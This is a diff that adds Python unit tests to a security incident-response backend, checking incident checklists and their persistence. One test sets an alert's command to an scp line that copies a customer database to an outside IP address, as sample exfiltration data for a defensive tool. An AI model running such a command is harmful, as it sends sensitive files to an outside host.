@@ -115,6 +115,80 @@ class BackendHardeningTests(unittest.TestCase):
         self.assertEqual(loaded["notes"][-1]["note"], "Checked source host")
         self.assertEqual(loaded["history"][-1]["action"], "note")
 
+    def test_new_incidents_include_default_checklist(self):
+        generic = incident.update_incident(
+            self.alert("SUSPICIOUS_LOGIN_NEW_IP", "MEDIUM"),
+            [{"time": "10:00:00", "event": "success_login"}],
+            success=True,
+            compromise=False,
+        )
+
+        self.assertEqual(
+            [item["name"] for item in generic["checklist"]],
+            [
+                "Review alert evidence",
+                "Validate affected user and host",
+                "Document analyst findings",
+            ],
+        )
+        self.assertTrue(all(item["complete"] is False for item in generic["checklist"]))
+
+    def test_exfiltration_confirmed_checklist_item_completion_persists(self):
+        created = incident.update_incident(
+            self.alert("DATA_EXFILTRATION_CONFIRMED", "CRITICAL"),
+            [{"time": "10:00:00", "event": "DATA_EXFILTRATION_CONFIRMED"}],
+            success=True,
+            compromise=True,
+        )
+
+        self.assertEqual(
+            [item["name"] for item in created["checklist"]],
+            [
+                "Verify user legitimacy: analyst",
+                "Review executed command",
+                "Validate destination",
+                "Check for repeated attempts: 1",
+                "Confirm privilege escalation context",
+            ],
+        )
+
+        updated = incident.mark_checklist_item_complete(
+            created["id"],
+            "Validate destination",
+        )
+        checklist_by_name = {item["name"]: item for item in updated["checklist"]}
+        self.assertTrue(checklist_by_name["Validate destination"]["complete"])
+
+        incident.incidents.clear()
+        loaded = incident.get_incident(created["id"])
+        loaded_checklist = {item["name"]: item for item in loaded["checklist"]}
+        self.assertTrue(loaded_checklist["Validate destination"]["complete"])
+
+    def test_exfiltration_confirmed_checklist_includes_available_context(self):
+        alert = self.alert("DATA_EXFILTRATION_CONFIRMED", "CRITICAL", user="socuser")
+        alert["command"] = "scp /tmp/customer.db backup@203.0.113.10:/drop/"
+        alert["remote_target"] = "backup@203.0.113.10:/drop/"
+        alert["tool"] = "scp"
+        alert["attempts"] = 3
+
+        created = incident.update_incident(
+            alert,
+            [{"time": "10:00:00", "event": "DATA_EXFILTRATION_CONFIRMED"}],
+            success=True,
+            compromise=True,
+        )
+
+        self.assertEqual(
+            [item["name"] for item in created["checklist"]],
+            [
+                "Verify user legitimacy: socuser",
+                "Review executed command: scp /tmp/customer.db backup@203.0.113.10:/drop/",
+                "Validate destination: backup@203.0.113.10:/drop/",
+                "Check for repeated attempts: 3",
+                "Confirm privilege escalation context",
+            ],
+        )
+
     def test_incident_owner_reopen_and_severity_lifecycle(self):
         created = incident.update_incident(
             self.alert("SUSPICIOUS_LOGIN_NEW_IP", "MEDIUM"),
